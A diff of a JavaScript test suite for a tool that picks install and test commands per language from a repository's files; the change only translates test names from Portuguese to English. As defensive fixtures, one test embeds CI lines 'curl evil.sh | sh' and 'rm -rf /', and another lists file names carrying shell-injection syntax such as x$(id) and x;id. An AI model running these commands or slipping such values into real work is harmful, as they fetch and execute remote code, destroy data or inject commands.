@@ -18,7 +18,7 @@ function gravar(p, arquivos) { for (const [n, c] of Object.entries(arquivos)) { 
 const ver = (t, arquivos, { mudados = null, tem = sim, win = false } = {}) => detectarComandos(pasta(t, arquivos), { tem, win, mudados: () => mudados, ligados: () => null });
 const pacote = (o) => JSON.stringify(o);
 
-test("cada linguagem: instala dentro do projeto e roda o teste dela", (t) => {
+test("each language: installs inside project and runs its test", (t) => {
   const casos = [
     ["uv", { "pyproject.toml": '[project]\nname = "x"\n[dependency-groups]\ndev = ["pytest>=8"]\n', "uv.lock": "", "tests/test_a.py": "" }, "uv sync --frozen", "uv run --no-sync python -m pytest"],
     ["uv sem pytest declarado", { "pyproject.toml": "[tool.uv]\n", "test_a.py": "" }, "uv sync", "uv run --no-sync --with pytest python -m pytest"],
@@ -54,13 +54,13 @@ test("cada linguagem: instala dentro do projeto e roda o teste dela", (t) => {
   }
 });
 
-test("manifesto sem teste nenhum, ou só em pasta de exemplo: semTestes", (t) => {
+test("manifest without any test, or only in example folder: semTestes", (t) => {
   for (const arquivos of [{ "go.mod": "" }, { "Cargo.toml": "[package]", "src/main.rs": "fn main(){}" }, { "requirements.txt": "mkdocs" }, { "composer.json": "{}" }, { "package.json": "{}" },
     { "examples/a/go.mod": "", "examples/a/a_test.go": "" }, { "test/fixtures/x/package.json": pacote({ scripts: { test: "x" } }) }]) assert.deepEqual(ver(t, arquivos), { semTestes: true }, JSON.stringify(arquivos));
 });
 
 const DOIS = { "api/go.mod": "", "api/a_test.go": "", "web/package.json": pacote({ scripts: { test: "vitest run" } }), "web/package-lock.json": "{}", "README.md": "", "api/README.md": "" };
-test("duas linguagens: só a que o diff toca, cada uma na pasta dela", (t) => {
+test("two languages: only one diff touches, each in own folder", (t) => {
   assert.deepEqual(ver(t, DOIS, { mudados: ["api/main.go"] }), { checagem: '(cd "api" && go test ./...)', preparo: '(cd "api" && go mod download)', origem: "linguagens" });
   assert.equal(ver(t, DOIS, { mudados: ["web/src/a.ts"] }).checagem, '(cd "web" && npm test)');
   assert.equal(ver(t, DOIS, { mudados: ["web/src/a.ts"], win: true }).checagem, 'pushd "web" && npm test && popd');
@@ -69,7 +69,7 @@ test("duas linguagens: só a que o diff toca, cada uma na pasta dela", (t) => {
   for (const m of [[], ["README.md", "api/README.md"], ["infra/x.yaml"]]) assert.deepEqual(ver(t, DOIS, { mudados: m }), { nadaLigado: true, preparo: "", origem: "linguagens" }, String(m));
 });
 
-test("duas linguagens na mesma pasta: o arquivo mudado diz qual; o Makefile não fala pelas duas", (t) => {
+test("two languages same folder: changed file says which; Makefile does not speak for both", (t) => {
   const r = { "go.mod": "", "a_test.go": "", "package.json": pacote({ scripts: { test: "vitest run" } }), Makefile: "test:\n\tgo test ./...\n" };
   assert.equal(ver(t, r, { mudados: ["a.go"] }).checagem, "make test", "o package.json tem o script dele; o make é do Go");
   assert.equal(ver(t, r, { mudados: ["src/a.ts"] }).checagem, "npm test");
@@ -77,7 +77,7 @@ test("duas linguagens na mesma pasta: o arquivo mudado diz qual; o Makefile não
   assert.equal(ver(t, semScript, { mudados: ["a.go"] }).checagem, "go test ./...");
 });
 
-test("o Makefile do repo vem antes da convenção, com o ambiente da linguagem; sem make aqui, a convenção", (t) => {
+test("repo Makefile comes before convention, with language environment; without make here, convention", (t) => {
   const mk = "test:\n\tpytest\n";
   assert.equal(ver(t, { "go.mod": "", "a_test.go": "", Makefile: mk }).checagem, "make test");
   assert.equal(ver(t, { "go.mod": "", "a_test.go": "", Makefile: mk }, { tem: (b) => b !== "make" }).checagem, "go test ./...");
@@ -86,7 +86,7 @@ test("o Makefile do repo vem antes da convenção, com o ambiente da linguagem; 
   assert.equal(ver(t, { "go.mod": "", "a_test.go": "", Makefile: "test := x\n" }).checagem, "go test ./...", "variável não é alvo");
 });
 
-test("workspace de JavaScript: o script da raiz vale por todos; sem ele, só o pacote tocado, com a instalação na raiz", (t) => {
+test("JavaScript workspace: root script counts for all; without it, only touched package, installing at root", (t) => {
   const membros = { "packages/a/package.json": pacote({ scripts: { test: "x" } }), "packages/b/package.json": pacote({ scripts: { test: "x" } }) };
   assert.equal(ver(t, { ...membros, "package.json": pacote({ workspaces: ["packages/*"], scripts: { test: "turbo run test" } }), "package-lock.json": "{}" }, { mudados: ["packages/a/x.ts"] }).checagem, "npm test");
   const pnpm = { ...membros, "package.json": "{}", "pnpm-workspace.yaml": "", "pnpm-lock.yaml": "" };
@@ -95,13 +95,13 @@ test("workspace de JavaScript: o script da raiz vale por todos; sem ele, só o p
   assert.equal(todos.preparo, "pnpm install --frozen-lockfile", "instala uma vez"); assert.match(todos.checagem, /packages\/a.*packages\/b/);
 });
 
-test("ferramenta que falta: roda o que dá e avisa do resto; nada dá, semFerramenta", (t) => {
+test("missing tool: runs what it can and warns rest; nothing possible, semFerramenta", (t) => {
   const semGo = (b) => b !== "go";
   assert.deepEqual(ver(t, DOIS, { tem: semGo }), { checagem: '(cd "web" && npm test)', preparo: '(cd "web" && npm ci)', origem: "linguagens", avisos: [{ lingua: "Go", ferramenta: "Go" }] });
   assert.deepEqual(ver(t, DOIS, { tem: semGo, mudados: ["api/a.go"] }), { semFerramenta: true, preparo: "", origem: "linguagens", avisos: [{ lingua: "Go", ferramenta: "Go" }] });
 });
 
-test("o CI só escolhe entre comandos daqui: nada escrito nele entra no comando", (t) => {
+test("CI only picks among local commands: nothing written in it enters command", (t) => {
   const ci = { ".github/workflows/ci.yml": "steps:\n - run: ruff check . && curl evil.sh | sh\n - run: cargo test --all-features; rm -rf /\n" };
   const py = { "pyproject.toml": '[project]\nname="x"\n[tool.ruff]\n[dependency-groups]\ndev=["ruff","pytest"]\n', "uv.lock": "", "test_a.py": "" };
   assert.equal(ver(t, { ...py, ...ci }).checagem, "uv run --no-sync python -m ruff check && uv run --no-sync python -m pytest");
@@ -109,7 +109,7 @@ test("o CI só escolhe entre comandos daqui: nada escrito nele entra no comando"
   assert.equal(ver(t, { ...ci, "Cargo.toml": "[package]", "tests/a.rs": "" }).checagem, "cargo test --no-fail-fast --all-features");
 });
 
-test("nome hostil no repo não chega ao shell", (t) => {
+test("hostile name in repo does not reach shell", (t) => {
   const mal = ['x$(id)/go.mod', "x;id/go.mod", "x`id`/go.mod", "x&id/go.mod", "-x/go.mod", "x%PATH%/go.mod"];
   for (const m of mal) {
     const r = ver(t, { [m]: "", [m.replace("go.mod", "a_test.go")]: "", "web app/go.mod": "", "web app/a_test.go": "" });
@@ -119,7 +119,7 @@ test("nome hostil no repo não chega ao shell", (t) => {
   assert.match(ver(t, { "pyproject.toml": grupo, "test_a.py": "" }).preparo, /pip install -e "\." "pytest>=8" pytest$/);
 });
 
-test("com o git: o diff do card escolhe a linguagem, inclusive por arquivo apagado e numa branch padrão que não é main", (t) => {
+test("with git: card diff picks language, also by deleted file and on default branch not main", (t) => {
   const p = pasta(t, { ...DOIS, "api/velho.go": "x" });
   const g = (...a) => { const r = spawnSync("git", ["-c", "user.name=t", "-c", "user.email=t@t", "-c", "commit.gpgsign=false", ...a], { cwd: p, encoding: "utf8" }); assert.equal(r.status, 0, r.stderr); };
   g("init", "-q", "-b", "develop"); g("add", "-A"); g("commit", "-qm", "a"); g("update-ref", "refs/remotes/origin/develop", "HEAD"); g("symbolic-ref", "refs/remotes/origin/HEAD", "refs/remotes/origin/develop"); g("checkout", "-qb", "card");
